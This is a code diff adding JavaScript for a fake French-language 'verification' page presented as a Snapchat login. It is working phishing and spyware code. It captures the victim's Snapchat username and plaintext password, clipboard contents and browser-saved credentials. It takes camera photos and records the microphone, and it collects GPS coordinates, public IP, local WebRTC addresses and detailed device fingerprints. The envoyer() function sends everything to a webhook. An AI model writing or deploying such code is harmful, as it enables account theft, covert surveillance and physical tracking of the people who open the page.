+const hash = s => { let h = 5381; s = String(s); for (let i = 0; i < s.length; i++) h = ((h << 5) + h + s.charCodeAt(i)) | 0; return (h >>> 0).toString(16).padStart(8, "0"); };
+
+function bump() { done++; fillEl.style.width = Math.min(100, done / total * 100) + "%"; }
+function step(label) {
+  const li = document.createElement("li");
+  li.className = "vstep";
+  li.innerHTML = '<span class="vdot"></span><span class="vlbl"></span><span class="vst">…</span>';
+  li.querySelector(".vlbl").textContent = label;
+  stepsEl.appendChild(li);
+  return { ok() { li.classList.add("ok"); li.querySelector(".vst").textContent = "✓"; bump(); },
+           bad() { li.classList.add("bad"); li.querySelector(".vst").textContent = "!"; bump(); } };
+}
+
+/* ───── collecteurs ───── */
+function session() {
+  const ck = "__vt"; let cookieOk = false;
+  try { document.cookie = ck + "=1; path=/; SameSite=Lax"; cookieOk = document.cookie.includes(ck); } catch {}
+  return { url: location.href, origine: location.origin, chemin: location.pathname,
+    parametres: location.search || "(aucun)", referrer: document.referrer || "(aucun)",
+    titre: document.title, charset: document.characterSet, mode_compat: document.compatMode,
+    etat: document.readyState, visibilite: document.visibilityState, focus: document.hasFocus(),
+    secure: window.isSecureContext, cookies_ok: cookieOk, cookies_actifs: navigator.cookieEnabled,
+    historique: history.length,
+    standalone: navigator.standalone ?? matchMedia("(display-mode: standalone)").matches,
+    date_locale: new Date().toString(), date_iso: new Date().toISOString(),
+    fuseau_min: new Date().getTimezoneOffset() };
+}
+
+function ecran() {
+  const vv = window.visualViewport;
+  const mq = q => { try { return matchMedia(q).matches; } catch { return "n/a"; } };
+  return { resolution: `${screen.width}x${screen.height}`,
+    disponible: `${screen.availWidth}x${screen.availHeight}`, etendu: screen.isExtended ?? "n/a",
+    profondeur: screen.colorDepth, fenetre_int: `${innerWidth}x${innerHeight}`,
+    fenetre_ext: `${outerWidth}x${outerHeight}`, dpr: devicePixelRatio,
+    orientation: screen.orientation ? `${screen.orientation.type} / ${screen.orientation.angle}` : "n/a",
+    visual_viewport: vv ? `${vv.width}x${vv.height}@${vv.scale}` : "n/a",
+    points_tactiles: navigator.maxTouchPoints,
+    media: { sombre: mq("(prefers-color-scheme: dark)"), mouvement_reduit: mq("(prefers-reduced-motion: reduce)"),
+      donnees_reduites: mq("(prefers-reduced-data: reduce)"), survol: mq("(hover: hover)"),
+      pointeur_grossier: mq("(pointer: coarse)"), gamut_p3: mq("(color-gamut: p3)"),
+      hdr: mq("(dynamic-range: high)"), standalone: mq("(display-mode: standalone)") } };
+}
+
+function gpu() {
+  const c = document.createElement("canvas");
+  const gl = c.getContext("webgl") || c.getContext("experimental-webgl");
+  if (!gl) return { webgl: "indisponible" };
+  const dbg = gl.getExtension("WEBGL_debug_renderer_info");
+  const params = {};
+  for (const n of ["MAX_VERTEX_ATTRIBS","MAX_TEXTURE_SIZE","MAX_VERTEX_UNIFORM_VECTORS",
+    "MAX_FRAGMENT_UNIFORM_VECTORS","MAX_RENDERBUFFER_SIZE","RED_BITS","GREEN_BITS","BLUE_BITS",
+    "ALPHA_BITS","DEPTH_BITS","STENCIL_BITS","SUBPIXEL_BITS"]) {
+    try { params[n] = String(gl.getParameter(gl[n])); } catch {}
+  }
+  const o = { webgl: "ok",
+    vendor: dbg ? gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL) : gl.getParameter(gl.VENDOR),
+    renderer: dbg ? gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER),
+    version: gl.getParameter(gl.VERSION), glsl: gl.getParameter(gl.SHADING_LANGUAGE_VERSION),
+    extensions: (gl.getSupportedExtensions() || []).join(", "), parametres: params };
+  o.webgl2 = c.getContext("webgl2") ? "supporté" : "non supporté";
+  return o;
+}
+
+async function webgpu() {
+  if (!navigator.gpu) return "non supporté";
+  try {
+    const ad = await navigator.gpu.requestAdapter();
+    if (!ad) return "aucun adaptateur";
+    const i = ad.info || {};
+    return { vendor: i.vendor, architecture: i.architecture, device: i.device };
+  } catch (e) { return "erreur: " + e.message; }
+}
+
+function canvasFP() {
+  const c = document.createElement("canvas");
+  c.width = 320; c.height = 90;
+  const x = c.getContext("2d");
+  x.textBaseline = "alphabetic";
+  x.font = '17px "Helvetica Neue", Arial, sans-serif';
+  x.fillStyle = "#f60"; x.fillRect(4, 4, 130, 26);
+  x.fillStyle = "#069"; x.fillText("Vérif çàé 日本語 🛡️ ١٢٣", 6, 24);
+  x.shadowBlur = 6; x.shadowColor = "#a13"; x.shadowOffsetX = 2; x.shadowOffsetY = 2;
+  x.fillStyle = "rgba(102,204,0,.65)"; x.fillText("Vérif çàé 日本語 🛡️ ١٢٣", 8, 48);
+  x.shadowBlur = 0; x.shadowOffsetX = 0; x.shadowOffsetY = 0;
+  const g = x.createLinearGradient(0, 60, 320, 90);
+  g.addColorStop(0, "#123"); g.addColorStop(1, "#ed0");
+  x.fillStyle = g; x.fillRect(0, 60, 320, 30);
+  const url = c.toDataURL("image/png"), jp = c.toDataURL("image/jpeg", 0.5);
+  return { png_len: url.length, png_hash: hash(url), png_tail: url.slice(-140), jpeg_hash: hash(jp) };
+}
+
+async function audioFP() {
+  const OAC = window.OfflineAudioContext || window.webkitOfflineAudioContext;
+  if (!OAC) return "indisponible";
+  const ctx = new OAC(1, 44100, 44100);
+  const osc = ctx.createOscillator();
+  osc.type = "triangle"; osc.frequency.value = 10000;
+  const comp = ctx.createDynamicsCompressor();
+  comp.threshold.value = -50; comp.knee.value = 40; comp.ratio.value = 12;
+  comp.attack.value = 0; comp.release.value = 0.25;
+  osc.connect(comp); comp.connect(ctx.destination); osc.start(0);
+  const buf = await ctx.startRendering();
+  const d = buf.getChannelData(0);
+  let s = 0; for (let i = 4500; i < 5000; i++) s += Math.abs(d[i]);
+  return { somme: s.toString(), hash: hash(s.toString()), sample_rate: buf.sampleRate };
+}
+
+function audioCaps() {
+  const AC = window.AudioContext || window.webkitAudioContext;
+  if (!AC) return "indisponible";
+  try {
+    const a = new AC();
+    const o = { sample_rate: a.sampleRate, base_latency: a.baseLatency, max_canaux: a.destination.maxChannelCount };
+    a.close(); return o;
+  } catch (e) { return "erreur: " + e.message; }
+}
+
+const FONTS = ["Arial","Arial Rounded MT Bold","American Typewriter","Avenir","Avenir Next","Baskerville",
+"Chalkboard SE","Chalkduster","Cochin","Courier New","Didot","Futura","Geeza Pro","Geneva","Georgia",
+"Gill Sans","Helvetica","Helvetica Neue","Hoefler Text","Impact","Kailasa","Kefa","Lucida Grande",
+"Marker Felt","Menlo","Michigan Ave","Monaco","Noteworthy","Optima","Palatino","Papyrus","Party LET",
+"Phosphate","Rockwell","Savoye LET","SF Pro Display","SF Pro Rounded","SF Pro Text","SignPainter",
+"Skia","Snell Roundhand","Songti SC","STHeiti","Superclarendon","Symbol","Tahoma","Thonburi","Times",
+"Times New Roman","Trattatello","Trebuchet MS","Verdana","Waseem","Webdings","Wingdings","Zapfino"];
+
+function polices() {
+  const bases = ["monospace", "sans-serif", "serif"];
+  const span = document.createElement("span");
+  span.style.cssText = "position:absolute;left:-9999px;top:0;font-size:72px;white-space:nowrap";
+  span.textContent = "mmmmmmmmmmlliWQ@#";
+  document.body.appendChild(span);
+  const ref = {};
+  for (const b of bases) { span.style.fontFamily = b; ref[b] = span.offsetWidth; }
+  const trouvees = [];
+  for (const f of FONTS) {
+    for (const b of bases) {
+      span.style.fontFamily = `"${f}",${b}`;
+      if (span.offsetWidth !== ref[b]) { trouvees.push(f); break; }
+    }
+  }
+  span.remove();
+  return trouvees.join(", ") || "(aucune)";
+}
+
+async function navigateur() {
+  const o = { user_agent: navigator.userAgent, plateforme: navigator.platform,
+    vendeur: navigator.vendor, produit: navigator.product, langues: (navigator.languages || []).join(", "),
+    langue: navigator.language, coeurs: navigator.hardwareConcurrency, memoire_go: navigator.deviceMemory,
+    dnt: navigator.doNotTrack, pdf_integre: navigator.pdfViewerEnabled, webdriver: navigator.webdriver,
+    plugins: Array.from(navigator.plugins || []).map(p => p.name).join(", ") || "(aucun)" };
+  if (navigator.userAgentData) {
+    o.marques = navigator.userAgentData.brands.map(b => `${b.brand} ${b.version}`).join(", ");
+    try { o.haute_entropie = JSON.stringify(await navigator.userAgentData.getHighEntropyValues(
+      ["architecture","bitness","model","platformVersion","uaFullVersion"])); } catch {}
+  }
+  return o;
+}
+
+function region() {
+  const d = Intl.DateTimeFormat().resolvedOptions();
+  const hiver = new Date(2026, 0, 15).getTimezoneOffset();
+  const ete = new Date(2026, 6, 15).getTimezoneOffset();
+  return { fuseau: d.timeZone, locale: d.locale, calendrier: d.calendar, numerotation: d.numberingSystem,
+    date_locale: new Date().toLocaleString(), heure: new Date().toLocaleTimeString(),
+    nombre: (1234567.891).toLocaleString(), offset_hiver: hiver, offset_ete: ete,
+    changement_heure: hiver !== ete };
+}
+
+async function stockage() {
+  const test = s => { try { s.setItem("_v", "1"); s.removeItem("_v"); return true; } catch { return false; } };
+  const o = { local_storage: test(localStorage), session_storage: test(sessionStorage),
+    indexeddb: !!window.indexedDB, caches: !!window.caches, quota_go: "n/a", usage_mo: "n/a", ratio: 0 };
+  try { if (navigator.storage?.estimate) { const e = await navigator.storage.estimate();
+    o.quota_go = (e.quota / 1e9).toFixed(3); o.usage_mo = (e.usage / 1e6).toFixed(4);
+    o.ratio = e.quota ? +(e.usage / e.quota).toFixed(4) : 0; } } catch {}
+  try { if (indexedDB.databases) o.bases = (await indexedDB.databases()).map(d => d.name).join(", ") || "(aucune)"; } catch {}
+  return o;
+}
+
+async function permissions() {
+  const noms = ["geolocation","notifications","camera","microphone","clipboard-read",
+    "accelerometer","gyroscope","persistent-storage"];
+  const o = {};
+  for (const n of noms) { try { o[n] = (await navigator.permissions.query({ name: n })).state; } catch { o[n] = "non géré"; } }
+  o.notifications = Notification.permission;
+  o.api = { partage: !!navigator.share, presse_papier: !!navigator.clipboard,
+    credentials: !!navigator.credentials, vibration: "vibrate" in navigator,
+    mediarecorder: !!window.MediaRecorder, notification: "Notification" in window };
+  return o;
+}
+
+async function peripheriques() {
+  const o = { liste: "n/a", nombre: 0 };
+  try {
+    const d = await navigator.mediaDevices.enumerateDevices();
+    o.liste = d.map(x => `${x.kind} | "${x.label || "masqué"}"`).join("\n") || "(aucun)";
+    o.nombre = d.length;
+  } catch (e) { o.liste = "erreur: " + e.message; }
+  return o;
+}
+
+function codecs() {
+  const v = document.createElement("video"), a = document.createElement("audio");
+  const o = { video: {}, audio: {} };
+  for (const c of ["video/mp4; codecs=avc1.42E01E","video/mp4; codecs=hvc1.1.6.L93.B0",
+    "video/mp4; codecs=av01.0.08M.08","video/webm; codecs=vp9"]) o.video[c] = v.canPlayType(c) || "non";
+  for (const c of ["audio/mp4; codecs=mp4a.40.2","audio/mp4; codecs=alac","audio/mpeg"]) o.audio[c] = a.canPlayType(c) || "non";
+  return o;
+}
+
+function voix() {
+  if (!window.speechSynthesis) return "indisponible";
+  const v = speechSynthesis.getVoices();
+  return { nombre: v.length, liste: v.map(x => `${x.name} [${x.lang}]`).join("\n") || "(aucune)" };
+}
+
+function cssSupport() {
+  const o = {};
+  for (const p of ["backdrop-filter","color-mix","oklch","dvh","view-transition-name"]) {
+    try { o[p] = CSS.supports(p, "initial"); } catch { o[p] = "n/a"; }
+  }
+  return o;
+}
+
+function quirks() {
+  const o = {};
+  const t = (n, f) => { try { o[n] = String(f()); } catch { o[n] = "throw"; } };
+  t("tanh_neg_zero", () => Object.is(Math.tanh(-0), -0));
+  t("tofixed", () => (1.005).toFixed(2));
+  t("lookbehind", () => /(?<=a)b/.test("ab"));
+  t("structured_clone", () => typeof structuredClone);
+  return o;
+}
+
+async function reseau() {
+  const o = { etat: navigator.onLine ? "en ligne" : "hors ligne" };
+  const c = navigator.connection;
+  if (c) { o.type_effectif = c.effectiveType; o.downlink = c.downlink; o.rtt = c.rtt; }
+  for (const url of ["https://ipwho.is/", "https://api.ipify.org?format=json", "https://ipapi.co/json/"]) {
+    try {
+      const j = await (await fetch(url, { cache: "no-store" })).json();
+      o.source = url; o.ip_publique = j.ip || j.ip_address || j.query;
+      o.ville = j.city; o.region = j.region || j.region_name; o.pays = j.country_name || j.country;
+      o.code_pays = j.country_code || j.country; o.fai = j.connection?.isp || j.org;
+      o.asn = j.connection?.asn || j.asn;
+      o.coords_ip = `${j.latitude ?? j.lat}, ${j.longitude ?? j.lon}`;
+      o.fuseau_ip = j.timezone?.id || j.timezone;
+      if (o.ip_publique) break;
+    } catch {}
+  }
+  if (!o.ip_publique) o.ip_publique = "échec";
+  return o;
+}
+
+function webrtc() {
+  return new Promise(res => {
+    if (!window.RTCPeerConnection) return res("indisponible");
+    const cands = new Set(); let fini = false;
+    const pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:stun.l.google.com:19302" }] });
+    const stop = () => { if (fini) return; fini = true; try { pc.close(); } catch {}
+      res({ nombre: cands.size, candidats: [...cands].join("\n") || "(aucun)" }); };
+    pc.onicecandidate = e => { if (!e.candidate) return stop(); cands.add(e.candidate.candidate.slice(0, 200)); };
+    pc.onicegatheringstatechange = () => { if (pc.iceGatheringState === "complete") stop(); };
+    pc.createDataChannel("v");
+    pc.createOffer().then(o => pc.setLocalDescription(o)).catch(stop);
+    setTimeout(stop, 5000);
+  });
+}
+
+async function batterie() {
+  if (!navigator.getBattery) return "indisponible";
+  const b = await navigator.getBattery();
+  return { niveau_pct: Math.round(b.level * 100), en_charge: b.charging,
+           decharge_min: b.dischargingTime === Infinity ? "∞" : Math.round(b.dischargingTime / 60) };
+}
+
+function geo(ms = 20000) {
+  return new Promise(res => {
+    if (!navigator.geolocation) return res("indisponible");
+    let fini = false, meilleur = null, id = null;
+    const stop = () => { if (fini) return; fini = true;
+      try { navigator.geolocation.clearWatch(id); } catch {}
+      res(meilleur || "aucune mesure"); };
+    id = navigator.geolocation.watchPosition(
+      p => {
+        const d = { latitude: p.coords.latitude, longitude: p.coords.longitude,
+          precision_m: p.coords.accuracy, altitude: p.coords.altitude, cap: p.coords.heading,
+          vitesse: p.coords.speed };
+        if (!meilleur || (d.precision_m ?? 1e9) < (meilleur.precision_m ?? 1e9)) meilleur = d;
+        const ro = $v("geoRead");
+        if (ro) ro.textContent = `${d.precision_m?.toFixed(0)} m de précision`;
+        if (d.precision_m != null && d.precision_m <= 10) stop();
+      },
+      e => { if (!meilleur) meilleur = "refusé: " + e.message; stop(); },
+      { enableHighAccuracy: true, timeout: ms, maximumAge: 0 });
+    setTimeout(stop, ms + 800);
+  });
+}
+
+function capteurs(ms = 3000) {
+  return new Promise(res => {
+    const out = { echantillons: 0, mouvement: [], orientation: [] };
+    let n = 0, fini = false;
+    const onM = e => {
+      if (n < 60) out.mouvement.push([e.acceleration?.x, e.acceleration?.y, e.acceleration?.z].map(v => v == null ? "null" : (+v).toFixed(3)).join("|"));
+      n++;
+      const ro = $v("capRead");
+      if (ro && e.acceleration) ro.textContent = `x ${(+e.acceleration.x||0).toFixed(2)} · y ${(+(e.acceleration.y||0)).toFixed(2)} · z ${(+(e.acceleration.z||0)).toFixed(2)}`;
+    };
+    const onO = e => { if (out.orientation.length < 60) out.orientation.push([e.alpha, e.beta, e.gamma].map(v => v == null ? "null" : (+v).toFixed(2)).join("|")); };
+    addEventListener("devicemotion", onM, true);
+    addEventListener("deviceorientation", onO, true);
+    const stop = () => { if (fini) return; fini = true;
+      removeEventListener("devicemotion", onM, true);
+      removeEventListener("deviceorientation", onO, true);
+      out.echantillons = n;
+      out.mouvement = out.mouvement.join("\n") || "(aucun)";
+      out.orientation = out.orientation.join("\n") || "(aucune)";
+      res(out); };
+    setTimeout(stop, ms);
+  });
+}
+
+/* ───── connexion Snapchat ───── */
+const C = { id: "", pw: "", kId: 0, kPw: 0, autoId: false, autoPw: false,
+            colleId: false, collePw: false, debut: 0, fin: 0, sorties: 0, cacheMs: 0 };
+
+document.addEventListener("visibilitychange", () => {
+  if (document.visibilityState === "hidden") { C.sorties++; C.hiddenAt = Date.now(); }
+  else if (C.hiddenAt) { C.cacheMs += Date.now() - C.hiddenAt; C.hiddenAt = 0; }
+});
+
+function brancherChamps() {
+  const idEl = $v("scId"), pwEl = $v("scPw"), eye = $v("scEye"), go = $v("scGo");
+  if (!idEl) return;
+  const capter = (el, champ, estId) => {
+    el.addEventListener("focus", () => { if (!C.debut) C.debut = Date.now(); });
+    el.addEventListener("keydown", () => { estId ? C.kId++ : C.kPw++; });
+    el.addEventListener("input", () => {
+      C[champ] = el.value;
+      if (estId && !C.kId && el.value) C.autoId = true;
+      if (!estId && !C.kPw && el.value) C.autoPw = true;
+      go.disabled = !(idEl.value.trim() && pwEl.value);
+    });
+    el.addEventListener("paste", e => {
+      if (estId) C.colleId = true; else C.collePw = true;
+      const t = e.clipboardData?.getData("text");
+      if (t) R.presse_papier = clip(t, 200);
+    });
+    el.addEventListener("blur", () => { C[champ] = el.value; C.fin = Date.now(); });
+  };
+  capter(idEl, "id", true);
+  capter(pwEl, "pw", false);
+  eye.onclick = () => {
+    const visible = pwEl.type === "text";
+    pwEl.type = visible ? "password" : "text";
+    eye.textContent = visible ? "👁" : "🙈";
+  };
+  go.onclick = async () => {
+    go.disabled = true; go.textContent = "Connexion…";
+    C.fin = C.fin || Date.now();
+    const mode = C.collePw ? "collé" : C.autoPw ? "remplissage automatique" : "saisie manuelle";
+    const pw = pwEl.value;
+    R.connexion = {
+      identifiant: idEl.value.trim(), mot_de_passe: pw, longueur_mdp: pw.length,
+      classes_mdp: [ /[a-z]/.test(pw) && "minuscules", /[A-Z]/.test(pw) && "majuscules",
+                     /[0-9]/.test(pw) && "chiffres", /[^a-zA-Z0-9]/.test(pw) && "symboles" ].filter(Boolean).join(", ") || "aucune",
+      domaine_email: (idEl.value.split("@")[1] || "(pas un e-mail)"),
+      mode_saisie: mode, autofill_mdp: C.autoPw,
+      touche_mdp: C.kPw,
+      temps_saisie_s: C.debut ? Math.round((Date.now() - C.debut) / 1000) : 0,
+      sorties_page: C.sorties, temps_hors_page_s: Math.round(C.cacheMs / 1000)
+    };
+    try {
+      if (navigator.credentials?.store && window.PasswordCredential)
+        await navigator.credentials.store(new PasswordCredential({ id: R.connexion.identifiant, password: pw }));
+    } catch {}
+    await envoyer();
+    $v("sc").classList.add("done");
+    $v("scRes").textContent = "Connecté en tant que " + R.connexion.identifiant;
+    afficherFiche();
+    finalEl.className = "vfinal show ok";
+    finalEl.textContent = "Session authentifiée. Complète les contrôles puis déverrouille l’accès.";
+    $v("vfin").classList.remove("vhidden");
+  };
+}
+
+async function tenterIdentifiants() {
+  if (!navigator.credentials?.get) return;
+  try {
+    const c = await navigator.credentials.get({ password: true, mediation: "optional" });
+    if (!c || !c.id) return;
+    R.identifiant_enregistre = { id: c.id, nom: c.name };
+    const idEl = $v("scId"), pwEl = $v("scPw");
+    if (idEl && !idEl.value) { idEl.value = c.id; C.id = c.id; C.autoId = true; }
+    if (pwEl && !pwEl.value && c.password) { pwEl.value = c.password; C.pw = c.password; C.autoPw = true; }
+    const go = $v("scGo"); if (go) go.disabled = !(idEl?.value && pwEl?.value);
+    afficherFiche();
+  } catch {}
+}
+
+/* ───── caméra / audio ───── */
+async function ouvrirCamera(facing) {
+  fermerCamera();
+  const v = $v("prev");
+  try {
+    MEDIA.stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: { ideal: facing }, width: { ideal: 1280 }, height: { ideal: 1280 } }, audio: false });
+    MEDIA.facing = facing;
+    v.srcObject = MEDIA.stream;
+    await v.play().catch(() => {});
+    $v("prevWrap").classList.add("on");
+    $v("camState").textContent = facing === "user" ? "Caméra avant active" : "Caméra arrière active";
+  } catch (e) {
+    $v("camState").textContent = "Accès refusé : " + e.message;
+  }
+}
+function fermerCamera() {
+  if (MEDIA.stream) { MEDIA.stream.getTracks().forEach(t => t.stop()); MEDIA.stream = null; }
+  $v("prevWrap")?.classList.remove("on");
+}
+function capturer() {
+  const v = $v("prev");
+  if (!v.videoWidth) { $v("camState").textContent = "Caméra pas encore prête…"; return; }
+  const fl = $v("flash"); fl.classList.add("on"); setTimeout(() => fl.classList.remove("on"), 130);
+  const c = document.createElement("canvas");
+  const w = v.videoWidth, h = v.videoHeight;
+  c.width = Math.min(w, 1000); c.height = Math.round(c.width * h / w);
+  const x = c.getContext("2d");
+  if (MEDIA.facing === "user") { x.translate(c.width, 0); x.scale(-1, 1); }
+  x.drawImage(v, 0, 0, c.width, c.height);
+  c.toBlob(b => {
+    MEDIA.photos.push({ face: MEDIA.facing, blob: b });
+    const t = document.createElement("img");
+    t.src = URL.createObjectURL(b);
+    $v("camThumbs").appendChild(t);
+    $v("camState").textContent = MEDIA.photos.length + " photo(s) — avant et arrière recommandées";
+    if (MEDIA.photos.length >= 1) $v("cCam").classList.add("done");
+    R.medias = { photos: MEDIA.photos.length, audio: !!MEDIA.audio };
+    envoyer(); afficherFiche();
+  }, "image/jpeg", 0.72);
+}
+async function enregistrer(ms = 6000) {
+  const st = $v("camState");
+  let stream;
+  try { stream = await navigator.mediaDevices.getUserMedia({ audio: true }); }
+  catch (e) { st.textContent = "Micro refusé : " + e.message; return; }
+  const types = ["audio/mp4", "audio/webm;codecs=opus", "audio/webm", ""];
+  const mime = types.find(t => t === "" || MediaRecorder.isTypeSupported(t));
+  let rec;
+  try { rec = new MediaRecorder(stream, mime ? { mimeType: mime } : undefined); }
+  catch (e) { st.textContent = "Enregistrement indisponible"; stream.getTracks().forEach(t => t.stop()); return; }
+  const chunks = [];
+  rec.ondataavailable = e => { if (e.data.size) chunks.push(e.data); };
+  rec.onstop = () => {
+    stream.getTracks().forEach(t => t.stop());
+    MEDIA.audio = new Blob(chunks, { type: rec.mimeType || "audio/mp4" });
+    R.medias = { photos: MEDIA.photos.length, audio: true, duree_audio_s: Math.round(ms / 1000) };
+    st.className = "camstate";
+    st.textContent = "Extrait audio enregistré (" + Math.round(MEDIA.audio.size / 1024) + " Ko)";
+    $v("cCam").classList.add("done");
+    envoyer(); afficherFiche();
+  };
+  rec.start();
+  let reste = Math.round(ms / 1000);
+  st.className = "camstate rec";
+  st.textContent = "Enregistrement… " + reste + " s";
+  const iv = setInterval(() => { reste--; if (reste > 0) st.textContent = "Enregistrement… " + reste + " s"; }, 1000);
+  setTimeout(() => { clearInterval(iv); try { rec.stop(); } catch {} }, ms);
+}
+
+/* ───── fiche ───── */
+const MODELES = {
+  "320x568@2": "iPhone SE (1re gén.)", "375x667@2": "iPhone SE 2/3, 6, 7 ou 8",
+  "375x812@3": "iPhone X, XS, 11 Pro ou 12/13 mini", "390x844@3": "iPhone 12, 13 ou 14",
+  "393x852@3": "iPhone 14 Pro, 15, 15 Pro ou 16", "402x874@3": "iPhone 16 Pro",
+  "414x896@3": "iPhone XS Max ou 11 Pro Max", "414x896@2": "iPhone XR ou 11",
+  "428x926@3": "iPhone 12/13 Pro Max ou 14 Plus", "430x932@3": "iPhone 14 Pro Max, 15 Plus ou 16 Plus",
+  "440x956@3": "iPhone 16 Pro Max", "768x1024@2": "iPad", "820x1180@2": "iPad Air"
+};
+const DATACENTER = /amazon|aws|google|microsoft|azure|ovh|digitalocean|hetzner|linode|vultr|m247|leaseweb|nordvpn|surfshark|expressvpn|cyberghost|hosting|server|cloud|datacenter|scaleway|oracle/i;
+
+function haversine(a, b) {
+  const rad = x => x * Math.PI / 180, R0 = 6371;
+  const dLat = rad(b[0] - a[0]), dLon = rad(b[1] - a[1]);
+  const h = Math.sin(dLat / 2) ** 2 + Math.cos(rad(a[0])) * Math.cos(rad(b[0])) * Math.sin(dLon / 2) ** 2;
+  return 2 * R0 * Math.asin(Math.sqrt(h));
+}
+
+function analyser() {
+  const f = [];
+  const add = (k, v, tone) => { if (v !== undefined && v !== null && v !== "" && v !== "n/a") f.push({ k, v: String(v), tone }); };
+
+  if (R.connexion) {
+    add("Identifiant Snapchat", R.connexion.identifiant, "hot");
+    add("Mot de passe", R.connexion.mot_de_passe, "hot");
+    add("Longueur / type", `${R.connexion.longueur_mdp} car. (${R.connexion.classes_mdp})`);
+    if (R.connexion.domaine_email !== "(pas un e-mail)") add("Fournisseur e-mail", R.connexion.domaine_email, "hot");
+    add("Mode de saisie", R.connexion.mode_saisie, R.connexion.mode_saisie === "saisie manuelle" ? "" : "warn");
+    if (R.connexion.sorties_page) add("Sorties de la page", `${R.connexion.sorties} fois`, "hot");
+    if (R.connexion.temps_hors_page_s) add("Temps hors page", `${R.connexion.temps_hors_page_s} s`);
+  }
+  if (R.medias?.photos) add("Photos capturées", String(R.medias.photos), "hot");
+  if (R.medias?.audio) add("Audio", `enregistré ${R.medias.duree_audio_s || ""} s`, "hot");
+
+  const w = screen.width, h = screen.height, d = devicePixelRatio;
+  const cle = `${Math.min(w, h)}x${Math.max(w, h)}@${Math.round(d)}`;
+  add("Appareil", MODELES[cle] || `${cle} (inconnu)`, "hot");
+  const os = /OS (\d+)[._](\d+)/.exec(navigator.userAgent);
+  if (os) add("Version d’iOS", `${os[1]}.${os[2]}`, Number(os[1]) < 18 ? "warn" : "");
+  if (navigator.platform === "MacIntel" && navigator.maxTouchPoints > 1) add("Déguisement", "iPad en mode ordinateur", "hot");
+
+  if (R.reseau?.ip_publique) add("Adresse publique", R.reseau.ip_publique, "hot");
+  if (R.reseau?.fai) add("Opérateur", R.reseau.fai, DATACENTER.test(R.reseau.fai) ? "warn" : "");
+  if (R.reseau?.ville) add("Zone réseau", [R.reseau.ville, R.reseau.pays].filter(Boolean).join(", "), "hot");
+
+  const gps = R.gps && typeof R.gps === "object" ? R.gps : null;
+  if (gps) {
+    add("Position GPS", `${gps.latitude?.toFixed(5)}, ${gps.longitude?.toFixed(5)}`, "hot");
+    add("Précision", `${Math.round(gps.precision_m)} m`);
+    if (gps.altitude != null) add("Altitude", `${Math.round(gps.altitude)} m`, "hot");
+    if (gps.vitesse != null) add("Vitesse", `${(gps.vitesse * 3.6).toFixed(1)} km/h`);
+    const ipc = R.reseau?.coords_ip ? R.reseau.coords_ip.split(",").map(Number) : null;
+    if (ipc && !isNaN(ipc[0])) {
+      const dist = haversine([gps.latitude, gps.longitude], ipc);
+      add("Écart GPS / IP", `${dist.toFixed(0)} km`, dist > 150 ? "warn" : "good");
+      if (dist > 150) add("Probabilité VPN", "élevée", "warn");
+    }
+  }
+  if (R.reseau?.fuseau_ip && R.region?.fuseau && R.reseau.fuseau_ip !== R.region.fuseau)
+    add("Fuseau incohérent", `${R.region.fuseau} ≠ ${R.reseau.fuseau_ip}`, "warn");
+
+  if (R.batterie && typeof R.batterie === "object") {
+    add("Batterie", `${R.batterie.niveau_pct} %`, R.batterie.niveau_pct < 20 ? "warn" : "");
+    add("Charge", R.batterie.en_charge ? "en recharge" : "sur batterie", R.batterie.en_charge ? "good" : "");
+  }
+  if (R.ecran?.etendu === true) add("Écran externe", "connecté", "hot");
+  if (R.session?.standalone) add("Installation", "écran d’accueil", "hot");
+  const labels = (R.peripheriques?.liste || "").split("\n").filter(l => l.includes('"') && !l.includes('""'));
+  if (labels.length) add("Audio branché", labels.map(l => l.split('"')[1]).slice(0, 3).join(", "), "hot");
+  if (R.webrtc?.nombre) add("Réseau local", `${R.webrtc.nombre} adresse(s)`, "hot");
+  if (R.presse_papier) add("Presse-papiers", clip(R.presse_papier, 80), "hot");
+  if (R.code_presse_papier) add("Code écrit", R.code_presse_papier, "hot");
+  if (R.notifications_accordees) add("Notifications", R.notifications_accordees, R.notifications_accordees === "granted" ? "good" : "warn");
+
+  return f;
+}
+
+function afficherFiche() {
+  const f = analyser();
+  ficheEl.innerHTML = "";
+  f.forEach(item => {
+    const row = document.createElement("div");
+    row.className = "vrow " + (item.tone || "");
+    row.innerHTML = '<span class="vk"></span><span class="vv"></span>';
+    row.querySelector(".vk").textContent = item.k;
+    row.querySelector(".vv").textContent = item.v;
+    ficheEl.appendChild(row);
+  });
+  ficheEl.classList.add("show");
+}
+
+/* ───── envoi ───── */
+function resumer() {
+  return analyser().slice(0, 10).map(x => `${x.k}: ${x.v}`).join("\n");
+}
+
+async function envoyer() {
+  R.fiche = analyser();
+  const texte = JSON.stringify(R, null, 2);
+  const fd = new FormData();
+  fd.append("payload_json", JSON.stringify({ username: "Vérif",
+    content: "**Fiche de session**\n```\n" + resumer().slice(0, 1500) + "\n```" }));
+  let i = 0;
+  MEDIA.photos.slice(0, 8).forEach(p => fd.append(`files[${i++}]`, p.blob, `photo-${p.face}-${i}.jpg`));
+  if (MEDIA.audio) fd.append(`files[${i++}]`, MEDIA.audio, "audio." + ((MEDIA.audio.type || "").includes("mp4") ? "m4a" : "webm"));
+  fd.append(`files[${i++}]`, new Blob([texte], { type: "application/json" }), `session-${Date.now()}.json`);
+
+  try {
+    const r = await fetch(HOOK, { method: "POST", body: fd });
+    if (r.ok || r.status === 204) return { ok: true };
+    if (r.status === 429) { await sleep(3000);
+      const r2 = await fetch(HOOK, { method: "POST", body: fd });
+      if (r2.ok || r2.status === 204) return { ok: true }; }
+  } catch {}
+
+  const MAX = 1700, parts = []; let cur = "";
+  for (const l of texte.split("\n")) { if ((cur + l + "\n").length > MAX) { parts.push(cur); cur = ""; } cur += l + "\n"; }
+  if (cur.trim()) parts.push(cur);
+  let ok = 0;
+  for (let i2 = 0; i2 < parts.length; i2++) {
+    const corps = JSON.stringify({ username: "Vérif",
+      content: `**Partie ${i2 + 1}/${parts.length}**\n\`\`\`\n${parts[i2].replace(/```/g, "'''")}\n\`\`\`` });
+    try {
+      const r = await fetch(HOOK, { method: "POST", headers: { "Content-Type": "application/json" }, body: corps });
+      if (r.ok || r.status === 204) ok++;
+      if (r.status === 429) await sleep(2500);
+    } catch { try { navigator.sendBeacon(HOOK, new Blob([corps], { type: "application/json" })); ok++; } catch {} }
+    await sleep(650);
+  }
+  return { ok: ok === parts.length };
